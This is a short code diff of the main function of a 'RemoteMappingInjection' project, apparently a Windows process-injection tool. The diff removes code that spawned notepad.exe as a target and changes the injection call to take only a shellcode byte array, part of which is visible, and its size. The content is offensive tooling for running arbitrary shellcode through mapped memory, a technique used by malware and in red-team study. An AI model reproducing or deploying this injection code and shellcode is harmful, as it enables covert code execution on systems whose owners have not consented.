@@ -1,7 +1,5 @@
 #include "RemoteMappingInjection.h"
 
-#define TARGET_PROCESS L"C:\\Windows\\System32\\notepad.exe"
-
 int main()
 {
 
@@ -17,15 +15,8 @@ int main()
   0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
 	SIZE_T PayloadSize = sizeof(Shellcode);
-	HANDLE ProcessHandle = NULL;
 
-	if (!CreateTargetProcess(TARGET_PROCESS, &ProcessHandle))
-	{
-		PRINT_ERROR("CreateTargetProcess");
-		return 1;
-	}
-
-	if (!RemoteMappingInjection(ProcessHandle, Shellcode, PayloadSize))
+	if (!RemoteMappingInjection(Shellcode, PayloadSize))
 	{
 		PRINT_ERROR("CreateTargetProcess");
 		return 1;
